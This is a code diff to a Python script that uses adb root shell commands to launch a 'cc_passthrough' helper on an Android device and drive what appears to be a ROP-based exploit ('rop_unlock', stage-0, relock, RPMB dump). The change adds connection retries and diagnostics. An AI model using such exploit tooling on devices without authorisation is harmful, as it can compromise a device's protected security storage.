@@ -179,9 +179,25 @@ def main():
     rop_unlock.init_tw('./tw')
     root_sh(serial, 'pkill -x cc_passthrough 2>/dev/null; sleep 0.3; setsid /data/local/tmp/cc_passthrough %d '
             '>/data/local/tmp/cc_pt_stdout.log 2>&1 < /dev/null &' % PORT)
-    time.sleep(2)
     subprocess.check_call(['adb', '-s', serial, 'forward', 'tcp:%d' % PORT, 'tcp:%d' % PORT])
-    tcp = rop_unlock.TcpIkm(port=PORT)
+    tcp = None
+    last_err = None
+    for _attempt in range(10):
+        time.sleep(1.0)
+        try:
+            tcp = rop_unlock.TcpIkm(port=PORT)
+            break
+        except Exception as _e:
+            last_err = _e
+    if tcp is None:
+        rc, dout, derr = root_sh(serial, 'ls -l /data/local/tmp/cc_passthrough /data/local/tmp/rpmb_dump 2>&1; '
+                                 'echo ---cc_pt_stdout---; tail -20 /data/local/tmp/cc_pt_stdout.log 2>/dev/null; '
+                                 'echo ---ps---; ps -A | grep cc_passthrough')
+        diag = ((dout or '') + ('\n' + derr if (derr or '').strip() else '')).strip()
+        raise RuntimeError('cc_passthrough is not accepting connections on TCP %d (%s). It must exist and be '
+                           'executable at /data/local/tmp/cc_passthrough (the wrapper auto-pushes the bundled '
+                           'copy), and must survive the su session exit. Diagnostics:\n%s'
+                           % (PORT, last_err, diag[:1500]))
     hit = rop_unlock.do_stage0(tcp)
     print('[+] stage-0', {k: hex(v) for k, v in hit.items()}, flush=True)
     res = rop_unlock.perform_relock(tcp, hit, lambda: dump_fn(serial))
